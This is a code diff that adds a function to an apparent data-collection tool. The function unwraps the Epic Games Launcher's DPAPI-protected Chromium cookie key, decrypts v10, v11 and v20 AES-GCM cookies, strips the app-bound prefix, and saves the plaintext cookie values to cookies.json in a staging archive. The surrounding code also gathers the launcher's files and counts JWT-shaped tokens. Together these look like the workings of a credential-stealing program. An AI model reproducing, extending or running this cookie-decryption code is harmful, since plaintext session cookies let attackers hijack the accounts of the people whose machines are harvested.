@@ -16,6 +16,70 @@ static bool read_text_bounded(const fs::path& path, std::string& out) {
     return true;
 }
 
+// Epic's webcache is CEF: cookies are Chromium "v10/v20" AES-GCM envelopes,
+// the key DPAPI-wrapped in Local State. Decrypt in-collector so the archive
+// carries plaintext values (the raw encrypted DB is captured too, as backup).
+static void decrypt_epic_cookies(const fs::path& out) {
+    std::error_code ec;
+    Bytes key;
+    for (fs::directory_iterator it(out, ec), end; it != end && !ec; it.increment(ec)) {
+        if (!it->is_directory(ec)) continue;
+        fs::path state = it->path() / "Local State";
+        std::string text;
+        if (!read_text_bounded(state, text)) continue;
+        try {
+            J j = parse_json_text(text);
+            std::string enc = jstr(j.get("os_crypt"), "encrypted_key");
+            if (enc.empty()) continue;
+            Bytes raw = b64decode(enc);
+            if (raw.size() > 5 && std::memcmp(raw.data(), "DPAPI", 5) == 0)
+                raw.erase(raw.begin(), raw.begin() + 5);
+            Bytes plain = dpapi_unprotect(raw, {});
+            if (plain.size() == 32) { key = plain; break; }
+        } catch (...) {}
+    }
+    if (key.size() != 32) {
+        logmsg("epic: cookies sealed (no os_crypt key)");
+        return;
+    }
+    for (fs::directory_iterator it(out, ec), end; it != end && !ec; it.increment(ec)) {
+        if (!it->is_directory(ec)) continue;
+        fs::path db = it->path() / "Cookies";
+        if (!fs::is_regular_file(db, ec)) continue;
+        fs::path tmp = it->path() / "Cookies.read";
+        if (!copy_live(db, tmp)) continue;
+        std::vector<std::vector<std::string>> rows, cookie_rows;
+        if (db_query(tmp, "SELECT host_key,name,path,expires_utc,encrypted_value FROM cookies", rows)) {
+            for (const auto& r : rows) {
+                if (r.size() < 5) continue;
+                Bytes blob(r[4].begin(), r[4].end());
+                std::string value;
+                if (blob.size() > 15 &&
+                    (std::memcmp(blob.data(), "v10", 3) == 0 ||
+                     std::memcmp(blob.data(), "v11", 3) == 0 ||
+                     std::memcmp(blob.data(), "v20", 3) == 0)) {
+                    Bytes ct(blob.begin() + 3, blob.end());
+                    Bytes nonce(ct.begin(), ct.begin() + 12);
+                    Bytes ct_tag(ct.begin() + 12, ct.end());
+                    Bytes plain = aes_gcm_decrypt(key, nonce, ct_tag, {});
+                    if (plain.size() > 32 && std::memcmp(blob.data(), "v20", 3) == 0)
+                        plain.erase(plain.begin(), plain.begin() + 32);  // app-bound prefix
+                    value = std::string(plain.begin(), plain.end());
+                } else {
+                    value = r[4];  // plaintext cookie
+                }
+                if (value.empty()) continue;
+                cookie_rows.push_back({r[0], r[1], r[2], r[3], safe_text(value)});
+            }
+        }
+        fs::remove(tmp, ec);
+        if (!cookie_rows.empty()) {
+            write_json_table(out / "cookies.json", {"host", "name", "path", "expires", "value"}, cookie_rows);
+            logmsg("epic: " + std::to_string(cookie_rows.size()) + " cookies decrypted");
+        }
+    }
+}
+
 static void collect_epic(const fs::path& stage) {
     std::error_code ec;
     fs::path saved = LOCAL / "EpicGamesLauncher" / "Saved";
@@ -82,6 +146,7 @@ static void collect_epic(const fs::path& stage) {
     }
     logmsg("epic: " + std::to_string(copied) + " files captured, " +
            std::to_string(tokens) + " jwt-shaped strings");
+    decrypt_epic_cookies(out);
 }
 
 void copy_extra(const fs::path& stage) {
